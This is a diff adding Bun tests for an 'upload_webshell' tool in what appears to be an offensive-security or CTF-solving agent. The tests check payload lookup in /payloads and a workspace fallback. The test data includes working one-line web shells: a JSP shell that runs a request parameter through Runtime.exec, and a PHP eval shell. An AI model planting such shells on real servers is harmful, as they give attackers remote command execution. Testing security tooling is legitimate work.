@@ -196,5 +196,75 @@ test("upload_webshell errors on non-existent payload", async () => {
             undefined,
             ctx,
         ),
-    ).rejects.toThrow(/不存在于 payload 库/)
+    ).rejects.toThrow(/不存在于 payload 库|或 workspace/)
+})
+
+// ── workspace 回退：用户从 Solver 面板传的文件落在 /root/workspace ──
+
+test("upload_webshell falls back to solver workspace when /payloads misses", async () => {
+    const { uploadWebshellTool } = await import("./upload-webshell")
+
+    const wsDir = mkdtempSync(join(tmpdir(), "tch-webshell-ws-"))
+    process.env.TCH_SOLVER_WORKSPACE = wsDir
+    try {
+        const jspBytes = new TextEncoder().encode("<%Runtime.getRuntime().exec(request.getParameter(\"c\"));%>")
+        Bun.write(join(wsDir, "cmd.jsp"), jspBytes)
+
+        const fetchMock = mock(async (url: string, init?: RequestInit) => {
+            const req = new Request(url, init)
+            const fd = await req.formData()
+            const file = fd.get("file") as File
+            expect(file.name).toBe("cmd.jsp")
+            expect(await file.text()).toBe(new TextDecoder().decode(jspBytes))
+            return new Response("uploaded", { status: 200 })
+        })
+        globalThis.fetch = fetchMock as unknown as typeof fetch
+
+        const result = await uploadWebshellTool.execute(
+            "tc-ws-1",
+            { target_url: "http://target.local/upload", payload: "cmd.jsp" },
+            undefined,
+            undefined,
+            ctx,
+        )
+
+        expect(result.details.upload_filename).toBe("cmd.jsp")
+        expect(result.details.uploaded_bytes).toBe(jspBytes.byteLength)
+    } finally {
+        delete process.env.TCH_SOLVER_WORKSPACE
+        rmSync(wsDir, { recursive: true, force: true })
+    }
+})
+
+test("upload_webshell prefers /payloads over workspace when both have the file", async () => {
+    const { uploadWebshellTool } = await import("./upload-webshell")
+
+    const wsDir = mkdtempSync(join(tmpdir(), "tch-webshell-ws-2-"))
+    process.env.TCH_SOLVER_WORKSPACE = wsDir
+    try {
+        // workspace 里放一个"假" shell，payloads 里 godzilla.php 是真内容
+        Bun.write(join(wsDir, "godzilla.php"), new TextEncoder().encode("FAKE-WORKSPACE-CONTENT"))
+
+        const fetchMock = mock(async (url: string, init?: RequestInit) => {
+            const req = new Request(url, init)
+            const fd = await req.formData()
+            const file = fd.get("file") as File
+            // 必须是 payloads 里那份，不是 workspace 的假内容
+            expect(await file.text()).toBe("<?php @eval($_POST['cmd']); ?>")
+            return new Response("ok", { status: 200 })
+        })
+        globalThis.fetch = fetchMock as unknown as typeof fetch
+
+        await uploadWebshellTool.execute(
+            "tc-ws-2",
+            { target_url: "http://target.local/upload.php", payload: "godzilla.php" },
+            undefined,
+            undefined,
+            ctx,
+        )
+        // assertion 在 mock 里；失败则 execute reject
+    } finally {
+        delete process.env.TCH_SOLVER_WORKSPACE
+        rmSync(wsDir, { recursive: true, force: true })
+    }
 })
